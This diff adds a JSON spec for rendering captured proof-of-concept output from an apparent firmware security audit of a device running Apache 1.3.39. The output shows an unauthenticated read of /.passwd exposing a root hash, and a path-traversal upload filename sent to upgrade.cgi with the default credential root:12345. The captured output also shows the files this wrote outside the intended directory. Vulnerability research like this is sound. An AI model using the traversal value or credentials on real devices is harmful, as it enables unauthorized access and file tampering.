@@ -1,0 +1,61 @@
+{
+ "output": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/PBI/3800D__B04-18/image/4_emulation.png",
+ "lang": "text",
+ "start_line": 1,
+ "hl_lines": [
+  [
+   7,
+   7
+  ],
+  [
+   12,
+   12
+  ],
+  [
+   16,
+   16
+  ],
+  [
+   18,
+   18
+  ],
+  [
+   22,
+   22
+  ],
+  [
+   27,
+   27
+  ],
+  [
+   32,
+   32
+  ],
+  [
+   35,
+   35
+  ],
+  [
+   37,
+   37
+  ],
+  [
+   40,
+   40
+  ],
+  [
+   42,
+   42
+  ],
+  [
+   45,
+   45
+  ],
+  [
+   46,
+   46
+  ]
+ ],
+ "title": "Level 1, full-system QEMU: /.passwd without login, upgrade.cgi behind Basic auth, traversal write as nobody (real captured output)",
+ "code": "[Level 1  qemu-system-sh4 -M r2d (TCG), TuxBoot SH4 zImage 5.15 + initramfs; vendor Apache/1.3.39 from target.tgz\n[  unmodified (sha256 in guest = firmware); rcS layout: tmpfs /var, /var/ftp/pub 777, Apache tree owned nobody:nobody]\n[  httpd children run as nobody; responses below are the raw files, Date/ETag headers left out of the picture]\n[  guest 10.10.70.48:80 -> host 127.0.0.1:40035]\n\n[01] GET /.passwd, no credentials                       01_get_passwd_noauth.raw\nHTTP/1.1 200 OK\nServer: Apache/1.3.39 (Unix)\nContent-Length: 19\nContent-Type: application/octet-stream\n\nroot:TfPLrFHU9Cqvo\n\n[03] POST /cgi-bin/upgrade.cgi, no credentials            03_post_traversal_noauth.raw\n     multipart filename=\"../../../usr/local/apache/htdocs/poc_b04_18_noauth.html\"\nHTTP/1.1 401 Authorization Required\nServer: Apache/1.3.39 (Unix)\nWWW-Authenticate: Basic realm=\" \"\nContent-Type: text/html; charset=iso-8859-1\n\n[06] same POST with  Authorization: Basic base64(root:12345)   06_post_traversal_auth.raw\nHTTP/1.1 200 OK\nServer: Apache/1.3.39 (Unix)\nContent-Type: text/html\n\n[07] GET /poc_b04_18.html, no credentials                07_get_written_file.raw\nHTTP/1.1 200 OK\nServer: Apache/1.3.39 (Unix)\nContent-Length: 23\nContent-Type: text/html\n\nB04-18-PoC-01ba4719c80b\n\n[guest serial console after the requests            poc/evidence/level1/fs-evidence.txt]\n-rw-r--r--    1 nobody   nobody          57 Jan  1 00:00 poc_plain_3800D.tgz\n----- files created by upgrade.cgi outside /var/ftp/pub (traversal) -----\n-rw-r--r--    1 nobody   nobody          23 Jan  1 00:00 /usr/local/apache/htdocs/poc_b04_18.html\n-rw-r--r--    1 nobody   nobody          23 Jan  1 00:00 /usr/local/apache/htdocs/poc_b04_18_6edd9f4a.html\n[content]\nB04-18-PoC-01ba4719c80b[eof]\n----- traversal into a world-writable directory (/tmp) -----\n-rw-r--r--    1 nobody   nobody          70 Jan  1 00:00 /tmp/poc_b04_18_tmp.txt\nB04-18-PoC-01ba4719c80b written into world-writable /tmp via traversal[eof]\n----- write attempt into a root-owned directory (/etc) -----\nls: /etc/poc_b04_18_root_owned: No such file or directory\npoc files in /etc: 0"
+}
